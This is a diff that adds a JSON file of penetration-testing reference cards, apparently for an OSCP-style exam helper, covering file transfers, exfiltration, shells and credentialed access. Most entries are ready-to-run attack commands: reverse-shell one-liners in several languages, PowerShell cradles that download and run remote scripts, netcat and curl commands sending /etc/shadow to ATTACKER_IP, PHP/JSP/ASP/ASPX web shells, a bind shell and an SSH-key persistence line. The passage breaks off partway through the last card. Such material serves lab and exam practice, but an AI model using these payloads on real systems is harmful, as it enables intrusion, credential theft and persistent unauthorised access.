@@ -1,0 +1,2520 @@
+[
+ {
+  "id": "v3-ref-0",
+  "phase": "Reference: File Transfers",
+  "title": "Linux file transfers",
+  "description": "Methods for transferring tools to Linux targets. Python HTTP server is the go-to. Always have multiple methods ready.",
+  "commands": [
+   {
+    "cmd": "python3 -m http.server 80",
+    "explanation": "Runs on KALI, in the directory holding the file. The target then pulls from you — this is the direction that normally works"
+   },
+   {
+    "cmd": "wget http://ATTACKER_IP/tool -O /tmp/tool && chmod +x /tmp/tool",
+    "explanation": "Runs on the TARGET: pull the file in and make it executable"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – File Transfers",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/exfiltration.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "updog",
+    "url": "https://github.com/sc0tfree/updog"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: File Transfer Techniques",
+    "url": "https://medium.com/@robertip/oscp-notes-useful-file-transfer-techniques-12efc3a8ff02"
+   },
+   {
+    "label": "File Transfer Cheatsheet - Win & Linux",
+    "url": "https://www.hackingarticles.in/file-transfer-cheatsheet-windows-and-linux/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Move a tool onto a Linux target, using a method that matches what the target actually has and what its firewall allows.",
+  "env": "either",
+  "expected": "python3 -m http.server logs one request line per download with a 200 status — that log is your fastest confirmation that the target reached you at all. On the target, wget prints a progress bar and a saved line; curl with -o prints its own progress. A file that arrives at zero bytes means the connection failed rather than that the download succeeded.",
+  "interpretation": "Almost everything here pulls from Kali to the target, which is the direction exam networks allow; scp is the exception and it needs credentials and inbound SSH. Decide by what the target has and what the network permits, and use your own HTTP server log as the diagnostic: no request logged means egress or the wrong address, a logged request with no file on the target means a write problem. The write problems are the ones people miss — /tmp is sometimes mounted noexec, so a downloaded tool refuses to run even though the transfer worked, and /dev/shm or the user's home directory is the usual fix. Remember chmod +x, since nothing in the transfer sets it. Use port 80 or 443 if 8080 is blocked, and prefer HTTP over the netcat method whenever you can, because netcat gives you no indication of whether the file arrived whole.",
+  "alternatives": [
+   {
+    "cmd": "curl http://ATTACKER_IP/tool -o /tmp/tool && chmod +x /tmp/tool",
+    "explanation": "Runs on the TARGET. Same direction, for a box with curl but no wget"
+   },
+   {
+    "cmd": "scp tool user@$IP:/tmp/",
+    "explanation": "Runs on KALI and pushes to the target. Needs SSH credentials and sshd reachable on the target",
+    "note": "This is the one method here that pushes from Kali rather than pulling from the target."
+   },
+   {
+    "cmd": "nc -lvnp 9001 < file.txt",
+    "explanation": "Runs on KALI: serve one file over a raw TCP port"
+   },
+   {
+    "cmd": "nc ATTACKER_IP 9001 > file.txt",
+    "explanation": "Runs on the TARGET: receive that file. Pair it with the listener above",
+    "note": "Netcat gives no integrity check and some builds do not close the connection, so the receiving side can appear to hang. Check the file size before running it."
+   },
+   {
+    "cmd": "bash -c 'cat < /dev/tcp/ATTACKER_IP/80 > /tmp/tool'",
+    "explanation": "Runs on the TARGET. Bash's /dev/tcp, for when wget and curl are both missing",
+    "note": "Requires bash specifically, not sh. A failed connection leaves a zero-byte file rather than an error."
+   },
+   {
+    "cmd": "cd /home/mark/evil && python3 -m http.server 80",
+    "explanation": "Runs on KALI. Serve the ~/evil directory, which holds linpeas.sh, nc.exe, agent.exe and the rest"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-1",
+  "phase": "Reference: File Transfers",
+  "title": "Windows file transfers",
+  "description": "Certutil, PowerShell, and SMB are the most reliable for Windows. Have all three ready.",
+  "commands": [
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/tool.exe C:\\Windows\\Temp\\tool.exe",
+    "explanation": "Runs on the TARGET. certutil, present on effectively every Windows version — the most portable option"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP/tool.exe -OutFile C:\\Windows\\Temp\\tool.exe\"",
+    "explanation": "Runs on the TARGET. Invoke-WebRequest. -OutFile is required, or the response goes to the console instead of to disk"
+   },
+   {
+    "cmd": "impacket-smbserver share . -smb2support",
+    "explanation": "Runs on KALI. Start the SMB server in the directory holding your tools"
+   },
+   {
+    "cmd": "copy \\\\ATTACKER_IP\\share\\tool.exe C:\\Windows\\Temp\\",
+    "explanation": "Runs on the TARGET. Copy in from that share — the fastest and most reliable method when 445 outbound is allowed"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – File Transfers",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/exfiltration.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "updog",
+    "url": "https://github.com/sc0tfree/updog"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "nc.exe binaries",
+    "url": "https://github.com/int0x33/nc.exe"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: File Transfer Techniques",
+    "url": "https://medium.com/@robertip/oscp-notes-useful-file-transfer-techniques-12efc3a8ff02"
+   },
+   {
+    "label": "File Transfer Cheatsheet - Win & Linux",
+    "url": "https://www.hackingarticles.in/file-transfer-cheatsheet-windows-and-linux/"
+   },
+   {
+    "label": "Windows for Pentester: BITSAdmin",
+    "url": "https://www.hackingarticles.in/windows-for-pentester-bitsadmin/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Move a tool onto a Windows target with a method that matches the PowerShell version, the Windows version and what the firewall allows.",
+  "env": "windows",
+  "expected": "certutil prints \"CertUtil: -URLCache command completed successfully\". iwr prints nothing on success with -OutFile. The impacket SMB server logs the incoming connection and the file access, and a successful copy prints \"1 file(s) copied\". A hang on copy with no output is a filtered 445, not a slow network.",
+  "interpretation": "Every one of these pulls from your Kali to the target, so the server side goes up first and its log is the diagnostic that tells you whether the target reached you. Choose by what the host supports: certutil for anything, Invoke-WebRequest for PowerShell 3 and later, WebClient when the PowerShell is older than that, bitsadmin for genuinely old hosts, SMB when 445 outbound is allowed, and \\\\tsclient when you already have an RDP session with a shared drive. The two mistakes that cost the most time are forgetting -OutFile, which prints the file to your console instead of writing it, and the Windows 10 guest-SMB refusal, which makes the unauthenticated impacket server look broken when it is working exactly as configured. Write somewhere you know is writable — C:\\Windows\\Temp and C:\\Users\\Public are the usual choices — and bear in mind that a successful transfer followed by an executable that will not run is normally antivirus, not a corrupted file.",
+  "alternatives": [
+   {
+    "cmd": "impacket-smbserver share . -smb2support -user test -password test",
+    "explanation": "Runs on KALI. The authenticated form of the SMB server, which Windows 10 and later require"
+   },
+   {
+    "cmd": "net use \\\\ATTACKER_IP\\share /user:test test && copy \\\\ATTACKER_IP\\share\\tool.exe C:\\Windows\\Temp\\",
+    "explanation": "Runs on the TARGET. Authenticate to the share first, then copy"
+   },
+   {
+    "cmd": "bitsadmin /transfer job /download /priority normal http://ATTACKER_IP/shell.exe C:\\Users\\Public\\shell.exe",
+    "explanation": "Runs on the TARGET. bitsadmin, for older hosts where certutil and PowerShell are restricted"
+   },
+   {
+    "cmd": "(New-Object System.Net.WebClient).DownloadFile(\"http://ATTACKER_IP/shell.exe\",\"C:\\Users\\Public\\shell.exe\")",
+    "explanation": "Runs on the TARGET. WebClient, which works on PowerShell versions too old to have Invoke-WebRequest"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "Runs on the TARGET, inside an RDP session. Copy netcat in from the ~/evil drive share",
+    "note": "\\\\tsclient only exists inside an RDP session with drive redirection enabled, and only for the directory you shared."
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\winpeas.exe C:\\Windows\\Temp\\winpeas.exe",
+    "explanation": "Runs on the TARGET, inside an RDP session. WinPEAS from the drive share, with no HTTP server needed"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
+    "explanation": "Runs on the TARGET, inside an RDP session. The ligolo agent from the drive share"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\SharpHound.exe",
+    "explanation": "Runs on the TARGET, inside an RDP session. SharpHound from the drive share"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-1a",
+  "phase": "Reference: File Transfers",
+  "title": "Base64 file transfer (no network tools needed)",
+  "description": "When wget, curl, certutil are all missing or blocked, base64 encode the file, paste it, and decode on target. Works when nothing else does.",
+  "commands": [
+   {
+    "cmd": "base64 -w0 tool.exe > tool.b64 && cat tool.b64",
+    "explanation": "Runs on KALI. Encode the file to a single line and print it, then copy that text"
+   },
+   {
+    "cmd": "echo '<BASE64_STRING>' | base64 -d > /tmp/tool && chmod +x /tmp/tool",
+    "explanation": "Runs on the LINUX target. Paste the string, decode it, make it executable"
+   },
+   {
+    "cmd": "certutil -decode encoded.b64 C:\\Windows\\Temp\\tool.exe",
+    "explanation": "Runs on the WINDOWS target, once the base64 text is in a file there. certutil -decode turns it back into the binary"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – File Transfers",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/exfiltration.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "CyberChef",
+    "url": "https://github.com/gchq/CyberChef"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: File Transfer Techniques",
+    "url": "https://medium.com/@robertip/oscp-notes-useful-file-transfer-techniques-12efc3a8ff02"
+   },
+   {
+    "label": "Transfer Filter Bypass: Exe2Hex",
+    "url": "https://www.hackingarticles.in/file-transfer-filter-bypass-exe2hex/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Move a file when every network transfer method is missing or blocked, using only the shell you already have.",
+  "env": "either",
+  "expected": "The encode step prints one long base64 line. A correct decode produces a file of exactly the original size — checking that size is the only real confirmation you have. A truncated or wrapped paste produces a short file, or a decode error, or a binary that fails to run with a format error.",
+  "interpretation": "This is the last-resort method and the direction works either way, which is why it is also useful for getting data out. Its limits are about the terminal, not the network. cmd.exe caps a command line at roughly 8191 characters, so anything beyond a small binary has to be split and appended in chunks, and any layer between you and the target that wraps lines, strips characters or re-encodes text will corrupt the payload silently. That is the failure to anticipate: the decode appears to succeed and you get a file of the wrong size that fails to execute, which is easy to mistake for antivirus. Always check the size against the original before running it. Keep -w0 on the encode so the base64 is one line, and prefer the PowerShell decode over echo for anything beyond trivial. It is slow and fiddly, so use it when nothing else is available rather than as a default.",
+  "alternatives": [
+   {
+    "cmd": "[IO.File]::WriteAllBytes('C:\\Windows\\Temp\\tool.exe',[Convert]::FromBase64String((Get-Content C:\\Windows\\Temp\\encoded.b64)))",
+    "explanation": "Runs on the WINDOWS target. The PowerShell decode, which handles larger files more comfortably than echo does",
+    "note": "Reads the base64 from a file as well, and handles a larger single operation than a pasted command line."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-1b",
+  "phase": "Reference: File Transfers",
+  "title": "Exfiltration techniques",
+  "description": "Getting data OUT of the target when outbound connections are restricted.",
+  "commands": [
+   {
+    "cmd": "nc -lvnp 9001 > loot.txt",
+    "explanation": "Runs on KALI. Listen first — the listener has to be up before the target sends"
+   },
+   {
+    "cmd": "nc ATTACKER_IP 9001 < /etc/shadow",
+    "explanation": "Runs on the TARGET. Push the file out to your listener"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – File Transfers",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/exfiltration.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   },
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: File Transfer Techniques",
+    "url": "https://medium.com/@robertip/oscp-notes-useful-file-transfer-techniques-12efc3a8ff02"
+   },
+   {
+    "label": "Transfer Filter Bypass: Exe2Hex",
+    "url": "https://www.hackingarticles.in/file-transfer-filter-bypass-exe2hex/"
+   },
+   {
+    "label": "File Transfer Cheatsheet - Win & Linux",
+    "url": "https://www.hackingarticles.in/file-transfer-cheatsheet-windows-and-linux/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get data off the target when the only direction that works is outbound from the target to you.",
+  "env": "either",
+  "expected": "The netcat listener prints a connection from the target and then exits with the file written locally. The HTTP POST shows up in whatever is listening on your side — a request with the file contents in the body. A received file of zero or unexpected size means the transfer failed, and netcat will not tell you that itself.",
+  "interpretation": "Direction is the whole decision. Outbound from the target to your Kali is the path that usually survives, which is why the netcat pair and the HTTP POST are the practical options and running a server on the target is the one to try last. Order matters for the pair: the listener goes up first, or the send fails with nothing to show for it. The trap in the POST line is on your side — Python's built-in HTTP server rejects POST with a 501, so a transfer that \"ran\" can have gone nowhere unless something that accepts a body was listening. Verify everything by size, because none of these methods confirms delivery. For small, high-value secrets, printing base64 to the terminal and copying it is often the fastest and most reliable route of all, since it needs no network path at all; for anything large it is the worst option, because wrapped or truncated text corrupts the result quietly.",
+  "alternatives": [
+   {
+    "cmd": "curl -X POST http://ATTACKER_IP/ -d @/etc/shadow",
+    "explanation": "Runs on the TARGET. HTTP POST with the file in the request body, for when raw TCP is blocked but HTTP is not",
+    "note": "python3 -m http.server answers POST with 501, so point this at something that accepts a POST body — a netcat listener will at least show you the request."
+   },
+   {
+    "cmd": "python3 -m http.server 80",
+    "explanation": "Runs on the TARGET. Serves files for you to pull, which requires inbound access to the target",
+    "note": "This is the one entry here that needs inbound access to the target, which exam networks usually block. Try it only after the outbound methods fail."
+   },
+   {
+    "cmd": "base64 -w0 /etc/shadow",
+    "explanation": "Runs on the TARGET. Print the file as base64 and copy it out of your terminal — no network transfer at all",
+    "note": "Reading /etc/shadow needs root, and pasted base64 corrupts easily if anything wraps the lines."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-2",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Reverse shell one-liners",
+  "description": "Quick reference for reverse shells in different languages. Set up listener FIRST.",
+  "commands": [
+   {
+    "cmd": "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
+    "explanation": "Runs on a Linux target. The most reliable Linux one-liner, but it needs a real bash — /bin/sh and dash do not have /dev/tcp"
+   },
+   {
+    "cmd": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP 443 >/tmp/f",
+    "explanation": "Runs on a Linux target. The fallback when the target's nc has no -e, which is most of them"
+   },
+   {
+    "cmd": "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('ATTACKER_IP',443);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII.GetBytes($r)),0,$r.Length)}\"",
+    "explanation": "Runs on a Windows target. The standard PowerShell callback; base64-encode it if quoting mangles it on the way in"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "revshells.com",
+    "url": "https://github.com/0dayCTF/reverse-shell-generator"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   },
+   {
+    "label": "Penelope handler",
+    "url": "https://github.com/brightio/penelope"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Cheat Sheet (payloads)",
+    "url": "https://medium.com/@cymtrick/oscp-cheat-sheet-5b8aeae085ad"
+   },
+   {
+    "label": "RCE to Shell Techniques",
+    "url": "https://robertscocca.medium.com/%EF%B8%8F%EF%B8%8F-rce-to-shell-techniques-696e55b23fee"
+   },
+   {
+    "label": "Upgrading Reverse Shells",
+    "url": "https://jonathanh.co.uk/blog/upgrading-reverse-shells"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get a callback from code execution on a target, using an interpreter that is actually present on it.",
+  "env": "either",
+  "expected": "On Kali the listener prints a connection from the target's address; on a Linux callback you get a shell prompt or, with the mkfifo and nc variants, no prompt at all but working commands. A Windows PowerShell callback typically gives you no prompt either — type whoami to confirm before assuming it failed.",
+  "interpretation": "The listener goes up on Kali first, every time — the most common reason a payload \"does not work\" is that nothing was listening when it fired. Choose the port for egress rather than habit: 443 and 80 leave restrictive networks when 4444 does not. Then choose the language by what is on the target, not by preference, and remember that the bash /dev/tcp form needs bash specifically and a context that actually runs a shell. Quoting is the other half of the problem: these one-liners are full of characters that a web parameter, a cmd.exe wrapper or a log-injection path will mangle, and a mangled payload fails the same way a blocked one does, so when a one-liner dies instantly, suspect the delivery before the technique. A raw callback is also fragile — no job control, no tab completion, and Ctrl+C kills it — so the first thing to do with a new Linux shell is upgrade it, and on Windows prefer the ConPtyShell pair if you can host the script.",
+  "alternatives": [
+   {
+    "cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"ATTACKER_IP\",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
+    "explanation": "Runs on a Linux target. Python, present on most Linux boxes"
+   },
+   {
+    "cmd": "php -r '$sock=fsockopen(\"ATTACKER_IP\",443);exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+    "explanation": "Runs on a Linux target. PHP, useful when your execution primitive is already PHP"
+   },
+   {
+    "cmd": "perl -e 'use Socket;$i=\"ATTACKER_IP\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'",
+    "explanation": "Runs on a Linux target. Perl, which is on older systems that have no python3"
+   },
+   {
+    "cmd": "ruby -rsocket -e'f=TCPSocket.open(\"ATTACKER_IP\",443).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
+    "explanation": "Runs on a Linux target. Ruby"
+   },
+   {
+    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP/powercat.ps1');powercat -c ATTACKER_IP -p 4444 -e cmd\"",
+    "explanation": "Runs on a Windows target. Powercat, a PowerShell netcat — no binary on disk, but the script has to come from your HTTP server",
+    "note": "Requires the .ps1 to be reachable on your HTTP server, and these public scripts are the ones AMSI flags most readily."
+   },
+   {
+    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress ATTACKER_IP -Port 4444\"",
+    "explanation": "Runs on a Windows target. Nishang's Invoke-PowerShellTcp, a full interactive PowerShell shell",
+    "note": "Same caveat: hosted script, and well known to AMSI."
+   },
+   {
+    "cmd": "stty raw -echo; (stty size; cat) | nc -lvnp 4444",
+    "explanation": "Runs on KALI. The listener half of ConPtyShell — start this before the client line below"
+   },
+   {
+    "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP/Invoke-ConPtyShell.ps1');Invoke-ConPtyShell -RemoteIp ATTACKER_IP -RemotePort 4444 -Rows 40 -Cols 120\"",
+    "explanation": "Runs on a Windows target. ConPtyShell, which gives a genuinely interactive Windows shell with tab completion. Pair it with the stty listener above",
+    "note": "Only works paired with the stty raw listener. Catching it with a plain nc gives you a garbled terminal."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-3",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Web shells & bind shells",
+  "description": "When reverse shells are blocked, use web shells (if file upload exists) or bind shells (open port on target).",
+  "commands": [
+   {
+    "cmd": "echo '<?php system($_GET[\"cmd\"]); ?>' > cmd.php",
+    "explanation": "Written on Kali, uploaded to the target. Access it as /cmd.php?cmd=whoami once it is somewhere the PHP interpreter will run it"
+   },
+   {
+    "cmd": "nc -lvnp 4444 -e /bin/sh",
+    "explanation": "Runs on the target: a bind shell you then connect to with nc $IP 4444. Needs the port to be reachable inbound"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   },
+   {
+    "label": "revshells.com",
+    "url": "https://github.com/0dayCTF/reverse-shell-generator"
+   },
+   {
+    "label": "Nishang",
+    "url": "https://github.com/samratashok/nishang"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Cheat Sheet (payloads)",
+    "url": "https://medium.com/@cymtrick/oscp-cheat-sheet-5b8aeae085ad"
+   },
+   {
+    "label": "Web Shells Penetration Testing",
+    "url": "https://www.hackingarticles.in/web-shells-penetration-testing/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get execution through an upload or an open port when an outbound reverse shell is not available.",
+  "env": "either",
+  "expected": "A working webshell returns the command output as plain text in the HTTP response — often unstyled and with no HTML around it. A failed one returns the source code verbatim (the interpreter is not handling that extension), a 403, or a 500. A bind shell gives you a prompt when you connect to the port.",
+  "interpretation": "A webshell needs three things to line up, and only the first is usually checked: the upload has to be accepted, the file has to land somewhere inside the served tree, and the server has to be configured to execute that extension. Seeing your own PHP source in the browser means the third condition failed — try .phtml or .php5, or find the extension the app itself serves. Match the shell to the platform rather than trying all of them: PHP on Apache or nginx, ASPX on current IIS, classic ASP only on old IIS, JSP on Tomcat. Bind shells are the less useful half of this card, because they need inbound access to a port on the target and exam firewalls generally allow outbound and not inbound; reach for one when outbound is specifically blocked, and be ready for the -e problem. Webshells are also the least stable foothold you can have — one request per command, no state between them — so use it to launch a proper reverse shell rather than to work from.",
+  "alternatives": [
+   {
+    "cmd": "<%Runtime.getRuntime().exec(request.getParameter(\"cmd\"));%>",
+    "explanation": "JSP webshell content, for a Tomcat or other Java server",
+    "note": "Needs to land where the Java container will compile it — usually inside a deployed webapp directory or a .war you upload."
+   },
+   {
+    "cmd": "<%eval request(\"cmd\")%>",
+    "explanation": "Classic ASP webshell content, for older IIS"
+   },
+   {
+    "cmd": "<%@ Page Language=\"C#\" %><%System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(\"cmd.exe\",\"/c \"+Request[\"c\"]){UseShellExecute=false,RedirectStandardOutput=true}).StandardOutput.ReadToEnd()%>",
+    "explanation": "ASPX webshell content, for a current IIS"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-3a",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Upgrading & stabilising shells",
+  "description": "Raw reverse shells are fragile. Upgrade immediately for tab completion, history, and Ctrl+C safety.",
+  "commands": [
+   {
+    "cmd": "rlwrap nc -lvnp 443",
+    "explanation": "Runs on KALI, before the callback. rlwrap wraps the listener and gives you arrow keys and history — the single cheapest improvement for a Windows shell"
+   },
+   {
+    "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")' && export TERM=xterm",
+    "explanation": "Runs on the TARGET, in the new shell. Spawns a PTY and sets a terminal type (step 1 of the full TTY upgrade)"
+   },
+   {
+    "cmd": "stty raw -echo; fg",
+    "explanation": "Runs on KALI after Ctrl+Z. Puts your own terminal into raw mode and foregrounds the shell — this is what gives you Ctrl+C and tab completion (step 2)"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "pwncat-cs",
+    "url": "https://github.com/calebstewart/pwncat"
+   },
+   {
+    "label": "Penelope handler",
+    "url": "https://github.com/brightio/penelope"
+   },
+   {
+    "label": "rlwrap",
+    "url": "https://github.com/hanslub42/rlwrap"
+   }
+  ],
+  "guides": [
+   {
+    "label": "RCE to Shell Techniques",
+    "url": "https://robertscocca.medium.com/%EF%B8%8F%EF%B8%8F-rce-to-shell-techniques-696e55b23fee"
+   },
+   {
+    "label": "Stabilizing a Shell - Full TTY",
+    "url": "https://medium.com/@varunrajamirtharaj/stabilizing-a-shell-getting-a-fully-functional-tty-31232897f2f5"
+   },
+   {
+    "label": "Upgrading Remote Shells (Windows)",
+    "url": "https://zweilosec.github.io/posts/upgrade-windows-shell"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Turn a raw callback into a terminal you can actually work in, with history, tab completion and a safe Ctrl+C.",
+  "env": "either",
+  "expected": "After step 2 you have a prompt that responds to tab completion and where Ctrl+C interrupts the remote command instead of killing the shell. Before it, Ctrl+C drops the whole session and tab does nothing.",
+  "interpretation": "The ordering matters and the two halves run in different places: the PTY spawn happens in the target's shell, then you suspend with Ctrl+Z on Kali, run the stty line on Kali, and the shell comes back fully interactive. Setting the window size afterwards stops curses programs and long commands from wrapping wrongly. The failure mode to know in advance: once you have put your terminal into raw mode, a shell that dies leaves your local terminal unusable — no echo, no newlines — and the fix is to type reset and press Enter, blind. For Windows targets none of the PTY trick applies; rlwrap on the listener is the practical improvement, and ConPtyShell is the real fix. Dropping an SSH key is a different goal from this card's: it buys you a stable way back in, but it also writes to disk on the target, so treat it as deliberate persistence.",
+  "alternatives": [
+   {
+    "cmd": "socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:443",
+    "explanation": "Runs on the TARGET. A socat callback that is fully interactive from the first keystroke, if socat is present there",
+    "note": "Requires socat on the target, which usually means transferring a static build first."
+   },
+   {
+    "cmd": "socat file:`tty`,raw,echo=0 tcp-listen:443",
+    "explanation": "Runs on KALI. The listener half of the socat pair — start it before the socat callback above"
+   },
+   {
+    "cmd": "mkdir -p ~/.ssh && echo '<YOUR_PUB_KEY>' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys",
+    "explanation": "Runs on the TARGET (Linux). Drops your public key for stable, repeatable SSH access instead of a fragile shell",
+    "note": "Needs a writable home directory, sshd running, and key authentication permitted. Useful for persistence, not a substitute for the TTY upgrade."
+   }
+  ],
+  "install": "rlwrap is not installed on a default Kali: sudo apt install rlwrap."
+ },
+ {
+  "id": "v3-shell-3",
+  "phase": "Reference: Shells & Payloads",
+  "title": "Credentialed shells — cred or hash → shell",
+  "description": "The most common exam move: you have a username + password (or NT hash) and need a shell. Which tool depends on what's open and whether the cred is LOCAL ADMIN. Check access first, then pick. Atlas auto-fills your active cred and converts it for a hash (-p→-H, user:password→-hashes :NT).",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password'",
+    "explanation": "CHECK FIRST. (Pwn3d!) means local admin, so psexec and wmiexec will give you SYSTEM. A bare [+] means the credential is valid but not administrative — try WinRM or RDP. Add --local-auth for a local (non-domain) account"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u user -p 'password'",
+    "explanation": "WinRM shell on 5985. Needs the user to be an administrator or in Remote Management Users. The cleanest Windows shell of the three; a hash credential renders as -H"
+   },
+   {
+    "cmd": "impacket-psexec domain.local/user:password@$IP",
+    "explanation": "SYSTEM shell over SMB. Needs LOCAL ADMIN. It creates and runs a service, which is the noisiest option here. For a local account use ./user instead of domain.local/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "evil-winrm",
+    "url": "https://github.com/Hackplayers/evil-winrm"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Lateral Movement",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/lateral-movement/index.html"
+   }
+  ],
+  "guides": [
+   {
+    "title": "Pick by port + privilege",
+    "text": "All of these need the cred to have rights on the target: psexec/wmiexec/smbexec need LOCAL ADMIN (give SYSTEM/admin), evil-winrm needs admin or Remote Management Users, RDP needs Remote Desktop Users. Check with nxc first — (Pwn3d!) = admin. Then pick by open port: 5985→evil-winrm, 445+admin→psexec/wmiexec, 3389→xfreerdp."
+   },
+   {
+    "title": "Cred vs hash vs local account",
+    "text": "Hash (PtH): Atlas converts automatically — nxc/evil-winrm -p→-H, impacket user:password→-hashes :NT, xfreerdp /p→/pth. LOCAL (non-domain) account: use ./user (impacket) or --local-auth (nxc) instead of domain.local/. Domain account: domain.local/user."
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether this credential gives you a shell on this host, and by which route, before spending time on any one tool.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A credential (password or NT hash) to test",
+    "need": "cred"
+   },
+   {
+    "text": "Target host chosen",
+    "need": "target"
+   },
+   {
+    "text": "Ports known — 445, 5985 and 3389 are what decide which tool can work",
+    "need": "scan"
+   }
+  ],
